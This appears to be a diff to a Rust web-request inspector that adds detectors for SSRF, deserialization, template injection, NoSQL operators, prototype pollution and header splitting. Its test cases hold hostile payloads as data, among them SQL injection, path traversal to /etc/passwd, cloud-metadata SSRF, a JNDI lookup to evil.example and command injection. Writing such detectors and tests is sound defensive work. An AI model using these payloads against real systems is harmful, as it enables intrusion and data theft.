@@ -477,6 +477,8 @@ impl Sink<'_> {
         let named = named.as_str();
         if !is_binary {
             self.extra(value, location, param, named, split);
+        } else if extra::serialized_stream(value) {
+            self.report_certain(location, named, "serialized_object", "Insecure Deserialization", 9.0);
         }
         // What is harmless by its form is not there for the signatures. A value
         // still encoded is looked at as the scan will read it.
@@ -558,9 +560,27 @@ impl Sink<'_> {
         if let Some(construct) = extra::sql_construct(value).or_else(|| decoded.as_deref().and_then(extra::sql_construct)) {
             self.report_certain(location, named, construct, "SQL Injection", SQL_CONSTRUCT_SCORE);
         }
+        self.constructs(value, decoded.as_deref(), location, named);
         // what MySQL would run, scanned like the value itself
         if let Some(unwrapped) = extra::unwrap_mysql_comments(decoded.as_deref().unwrap_or(value)) {
             self.judge(&unwrapped, location, param, false, split);
+        }
+    }
+
+    /// What the model has no signature for (see `extra::construct`).
+    fn constructs(&mut self, value: &[u8], decoded: Option<&[u8]>, location: &str, named: &str) {
+        // a visitor's Referer and Origin name where they come from, and people do come from anywhere
+        let names_a_place = location.starts_with("referer") || location == "header" && named.eq_ignore_ascii_case("origin");
+        if !names_a_place {
+            let text = decoded.unwrap_or(value);
+            let in_path = || extra::addresses_in_path(text).find_map(extra::construct).filter(|_| location == "url");
+            let decoded = decoded.filter(|decoded| *decoded != value);
+            if let Some((name, kind, score)) = extra::construct(value).or_else(|| decoded.and_then(extra::construct)).or_else(in_path) {
+                self.report_certain(location, named, name, kind, score);
+            }
+        }
+        if matches!(location, "url" | "url_param" | "cookie" | "header") && (extra::header_injection(value) || decoded.is_some_and(extra::header_injection)) {
+            self.report_certain(location, named, "header_injection", "HTTP Response Splitting", 8.0);
         }
     }
 
@@ -603,7 +623,7 @@ impl Sink<'_> {
             attack_types: BTreeSet::from([attack_type.to_string()]),
             scan: ScanResult { keyword_matches: vec![keyword.to_string()], ..Default::default() },
         };
-        self.best = Some(Hit { location: location.to_string(), param: param.to_string(), threat: ThreatLevel::High, final_score: score, finding });
+        self.best = Some(Hit { location: location.to_string(), param: param.to_string(), threat: ThreatLevel::of(score), final_score: score, finding });
     }
 }
 
@@ -652,9 +672,31 @@ impl ValueReceiver for Sink<'_> {
             self.report_certain(&location, &param, "xml_entity", "XML External Entity", 10.0);
             return 0;
         }
+        if value == extra::SERIALIZED_OBJECT_MARKER {
+            self.report_certain(&location, &param, "serialized_php_object", "Insecure Deserialization", 8.0);
+            return 0;
+        }
         // before the value is taken apart: a report is known by its beginning
         if self.reported(value, &location, &param) {
             return 0;
+        }
+        // a name that is an attack whatever its value
+        let key_too = || (key != param.as_bytes()).then(|| String::from_utf8_lossy(key)).and_then(|key| extra::name_construct(&key));
+        if let Some((name, kind, score)) = extra::name_construct(&param).or_else(key_too) {
+            self.report_certain(&location, &param, name, kind, score);
+        }
+        // A form of one field arrives whole, as `name=value`: what is looked
+        // for in a name, or at the start of a value, is looked for in its halves
+        if is("body") && param.is_empty() {
+            let name_end = value.iter().take(256).position(|c| !(c.is_ascii_alphanumeric() || b"_.-$[]'\"%".contains(c)));
+            if let Some(equals) = name_end.filter(|at| value[*at] == b'=' && *at > 0) {
+                let name = String::from_utf8_lossy(&unescape(&value[..equals])).into_owned();
+                // decoded and no more: `unescape` also lowers the case, which says what a stream is
+                let field = decode_percent(&value[equals + 1..]);
+                if let Some((keyword, kind, score)) = extra::name_construct(&name).or_else(|| extra::construct(&field)) {
+                    self.report_certain(&location, &name, keyword, kind, score);
+                }
+            }
         }
 
         // The name itself can carry the attack
@@ -807,6 +849,13 @@ fn hides_as_xml(body: &[u8]) -> bool {
 }
 
 /// `%41` to `A`, where the text is URL-encoded at all. A plus sign stays a plus.
+/// Whether text begins as UTF-16 or UTF-32 does: with a byte order mark, or
+/// with a zero byte in every character of its first few.
+fn wide_text(start: &[u8]) -> bool {
+    let start = &start[..start.len().min(32)];
+    start.starts_with(&[0xff, 0xfe]) || start.starts_with(&[0xfe, 0xff]) || start.len() >= 4 && start.iter().filter(|c| **c == 0).count() * 3 >= start.len()
+}
+
 fn decode_percent(text: &[u8]) -> Vec<u8> {
     if !check_url_encoded(text) {
         return text.to_vec();
@@ -906,9 +955,13 @@ impl<'a> Inspector<'a> {
         }
 
         // A finding in the address as a whole is only believed if one of its path
-        // segments is suspicious by itself; a keyword that is a path already is.
+        // segments is suspicious by itself; a keyword that is a path already is,
+        // and so is what was found without scoring (it has no pattern group).
         let doubtful = self.sink.best.as_ref().is_some_and(|hit| {
-            hit.finding.score != 0.0 && hit.location == stage && !hit.finding.scan.keyword_matches.iter().any(|kw| kw.starts_with('/'))
+            hit.finding.score != 0.0
+                && hit.location == stage
+                && !hit.finding.patterns.is_empty()
+                && !hit.finding.scan.keyword_matches.iter().any(|kw| kw.starts_with('/'))
         });
         if doubtful {
             let whole = self.sink.best.take();
@@ -940,12 +993,19 @@ impl<'a> Inspector<'a> {
         self.deep.key.pop(true);
     }
 
-    /// Credentials. A token is opaque and left alone unless it is a JWT that
-    /// claims to need no signature; Basic credentials are decoded first, since a
-    /// user name is as good a place for an attack as any form field.
+    /// Credentials. A token is opaque and left alone while it is written as
+    /// tokens are (letters, digits and `-._~+/=`), but for a JWT that claims to
+    /// need no signature; Basic credentials are decoded first, since a user name
+    /// is as good a place for an attack as any form field. Anything else is
+    /// text a backend reads, and is scanned: in Digest credentials each value
+    /// by itself, so that their quotes and commas do not count.
     fn authorization(&mut self, name: &[u8], value: &[u8]) {
         let scheme = |prefix: &str| starts_with_ignoring_case(value, prefix).then(|| &value[prefix.len()..]);
+        let opaque = |token: &[u8]| token.trim_ascii().iter().all(|c| c.is_ascii_alphanumeric() || b"-._~+/=".contains(c));
         if let Some(token) = scheme("bearer ") {
+            if !opaque(token) {
+                return self.header_value(name, value);
+            }
             let Some(dot) = token.iter().position(|c| *c == b'.') else {
                 return;
             };
@@ -968,6 +1028,27 @@ impl<'a> Inspector<'a> {
                 Some(decoded) => self.header_value(name, &decoded),
                 None => self.header_value(name, value),
             }
+        } else if let Some(mut fields) = scheme("digest ") {
+            // name="value" or name=value, separated by commas
+            while let Some(equals) = fields.iter().position(|c| *c == b'=') {
+                let rest = &fields[equals + 1..];
+                let (field, after) = match rest.first() {
+                    Some(b'"') => {
+                        let end = rest[1..].iter().position(|c| *c == b'"').map_or(rest.len(), |at| at + 1);
+                        (&rest[1..end], end + 1)
+                    }
+                    _ => {
+                        let end = rest.iter().position(|c| *c == b',').unwrap_or(rest.len());
+                        (&rest[..end], end)
+                    }
+                };
+                if !opaque(field) {
+                    self.header_value(name, field);
+                }
+                fields = &rest[after.min(rest.len())..];
+            }
+        } else if !opaque(value) {
+            self.header_value(name, value);
         }
     }
 
@@ -993,7 +1074,10 @@ impl<'a> Inspector<'a> {
         } else if same_name(name, "authorization") {
             self.authorization(name, value);
         } else if self.is_clean(name, value) {
-            // nothing to do
+            // Not scored. The shapes are loose, though, and what needs no
+            // scoring to be an attack is one in a well-shaped header too.
+            let decoded = value.iter().any(|c| matches!(c, b'%' | b'&' | b'\\' | b'+')).then(|| unescape(value));
+            self.sink.constructs(value, decoded.as_deref(), "header", &String::from_utf8_lossy(name));
         } else if same_name(name, "user-agent") {
             let stripped = self.model.signatures.user_agent_prefix.sub(value, b"");
             self.header_value(name, &stripped);
@@ -1092,6 +1176,12 @@ impl<'a> Inspector<'a> {
         }
         if self.body_len == 0 && matches!(self.content_type, ContentType::Xml | ContentType::Html | ContentType::Unknown) && hides_as_xml(data) {
             self.sink.report_certain("body", "", "xml_encoding", "Evasion Techniques", 9.0);
+        }
+        // JSON is UTF-8 (RFC 8259) and so is a form. Either of them written
+        // two bytes to a character reads as nothing to the signatures and as
+        // text to a backend that honours the charset or the byte order mark.
+        if self.body_len == 0 && matches!(self.content_type, ContentType::Json | ContentType::UrlEncoded) && wide_text(data) {
+            self.sink.report_certain("body", "", "body_encoding", "Evasion Techniques", 9.0);
         }
         if self.content_type == ContentType::UrlEncoded && self.body.is_none() {
             self.form.extend_from_slice(data);
@@ -1308,6 +1398,18 @@ mod tests {
             ("/newsletter", vec![form], Some(b"email=jane.doe%40example.com")),
             ("/account", vec![("Authorization", "Basic amFuZS5kb2VAZXhhbXBsZS5jb206Y29ycmVjdCBob3JzZSBiYXR0ZXJ5")], None),
             ("/api/me", vec![("Authorization", "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c")], None),
+            ("/api/me", vec![("Authorization", "Token 9944b09199c62bcf9418ad846dd0e4bbdfc6ee4b")], None),
+            // what looks like the detections of our own and is not
+            ("/contact", vec![form], Some(b"message=http%3A%2F%2Flocalhost%3A3000+shows+your+logo+in+dev%2C+is+that+a+bug%3F&name=Sam")),
+            ("/go?url=https%3A%2F%2Fshop.example%2Fcart%3Fa%3D1", vec![("Referer", "http://localhost:3000/dev"), ("Origin", "http://localhost:3000")], None),
+            ("/api/articles?filters[title][$eq]=hello&filters[views][$gt]=10", vec![], None),
+            ("/api/find", vec![json], Some(br#"{"filter":{"age":{"$gt":18},"status":{"$in":["a","b"]}}}"#)),
+            ("/support", vec![json], Some(br#"{"error":"java.lang.RuntimeException: connection reset","note":"see the constructor of our prototype in the class module"}"#)),
+            ("/avatar", vec![json], Some(br#"{"image":"data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk"}"#)),
+            ("/mail", vec![json], Some(br#"{"body":"Your order ships soon. To set the app up, copy docs/.env.example and edit it."}"#)),
+            ("/.well-known/security.txt", vec![], None),
+            ("/api/me", vec![("Authorization", r#"Digest username="jane", realm="members@shop.example", nonce="dcd98b7102dd2f0e8b11d0f600bfb0c093", uri="/api/me?page=2", qop=auth, nc=00000001, cnonce="0a4f113b", response="6629fae49393a05397450978507c4ef1", opaque="5ccc069c403ebaf9f0171e9517f40e41""#)], None),
+            ("/sensor", vec![json], Some(br#"{"sensor_data":"7a74G7m23Vrp0o5c9;1;2;<x>;'--"}"#)),
             ("/feed", vec![("Content-Type", "application/xml")], Some(b"<?xml version=\"1.0\" encoding=\"Shift_JIS\"?><feed><title>news</title></feed>")),
             // what browsers and their scripts send on their own
             ("/csp", vec![("Content-Type", "application/csp-report")], Some(br#"{"csp-report":{"document-uri":"https://shop.example/","original-policy":"default-src 'none'; script-src 'self' 'unsafe-inline' 'unsafe-eval' https://cdn.example; img-src data: https:; report-uri /csp","blocked-uri":"inline"}}"#)),
@@ -1359,6 +1461,34 @@ mod tests {
             ("protobuf text", "/rpc", vec![("Content-Type", "application/x-protobuf")], Some(b"\x0a\x2e' UNION SELECT username,password FROM users--\x12\x02ab"), "body"),
             ("path traversal for a style sheet", "/static/..%2f..%2f..%2fetc%2fpasswd%00.css", vec![], None, "url"),
             ("token-like cookie", "/", vec![("Cookie", "session=1'+UNION+SELECT+username,password+FROM+users--")], None, "cookie"),
+            // what the model has no signature for
+            ("cloud metadata", "/fetch?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F", vec![], None, "url_param"),
+            ("loopback address", "/api/hooks", vec![json], Some(br#"{"callback":"http://127.0.0.1:6379/"}"#), "body"),
+            ("address in the path", "/proxy/gopher://10.0.0.5:11211/_stats", vec![], None, "url"),
+            ("address in a well-shaped header", "/", vec![("User-Agent", "http://2130706433/")], None, "header"),
+            ("stream wrapper", "/view?page=php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3Dindex.php", vec![], None, "url_param"),
+            ("repository file", "/static/..%2f.git/config", vec![], None, "url"),
+            ("java object", "/api/session", vec![form], Some(b"state=rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3Rvcg"), "body"),
+            ("gadget class", "/api/parse", vec![json], Some(br#"{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"rmi://evil.example/a"}"#), "body"),
+            ("php object", "/api/cart", vec![form], Some(b"cart=O%3A8%3A%22stdClass%22%3A1%3A%7Bs%3A1%3A%22a%22%3Bi%3A1%3B%7D&x=1"), "body"),
+            ("template internals", "/hello?name=%7B%7B%27%27.__class__.__mro__%5B1%5D.__subclasses__()%7D%7D", vec![], None, "url_param"),
+            ("template probe", "/hello?name=%24%7B7*7%7D", vec![], None, "url_param"),
+            ("query operator", "/api/login", vec![json], Some(br#"{"username":"admin","password":{"$ne":null}}"#), "body"),
+            ("query operator in a form", "/api/login", vec![form], Some(b"username=admin&password[$ne]=x"), "body"),
+            ("query code", "/api/find", vec![json], Some(br#"{"$where":"this.a == this.b"}"#), "body"),
+            ("prototype key", "/api/merge", vec![json], Some(br#"{"__proto__":{"isAdmin":true}}"#), "body"),
+            ("prototype key in a one-field form", "/api/merge", vec![form], Some(b"constructor.prototype.debug=true"), "body"),
+            ("class loader", "/app?class.module.classLoader.resources.context.parent.pipeline.first.pattern=x", vec![], None, "url_param"),
+            ("response header", "/go?to=%2Fhome%0d%0aSet-Cookie:%20admin=1", vec![], None, "url_param"),
+            ("json in utf-16", "/api/search", vec![json], Some(b"\xff\xfe{\x00\"\x00q\x00\"\x00:\x00\"\x00<\x00s\x00c\x00r\x00i\x00p\x00t\x00>\x00\"\x00}\x00"), "body"),
+            // what used to go unread
+            ("attribute of a harmless tag", "/s?q=%3Cspan%20title%3D%221%20UNION%20SELECT%20username%2Cpassword%20FROM%20users--%22%3Ehi%3C%2Fspan%3E", vec![], None, "url_param"),
+            ("command in an attribute", "/api", vec![json], Some(br#"{"msg":"<p class=\"; cat /etc/passwd\">hi</p>"}"#), "body"),
+            ("key after sensor data", "/api", vec![json], Some(br#"{"sensor_data":"x","q":"1 UNION SELECT username,password FROM users--"}"#), "body"),
+            ("digest credentials", "/", vec![("Authorization", r#"Digest username="${jndi:ldap://evil.example/a}", realm="x""#)], None, "header"),
+            ("credentials of an unknown scheme", "/", vec![("Authorization", "Token 1' UNION SELECT username,password FROM users--")], None, "header"),
+            ("credentials without a scheme", "/", vec![("Authorization", "1' UNION SELECT username,password FROM users--")], None, "header"),
+            ("bearer that is no token", "/", vec![("Authorization", "Bearer 1' UNION SELECT username,password FROM users--")], None, "header"),
         ];
         let mut missed = Vec::new();
         for (what, uri, headers, body, location) in cases {
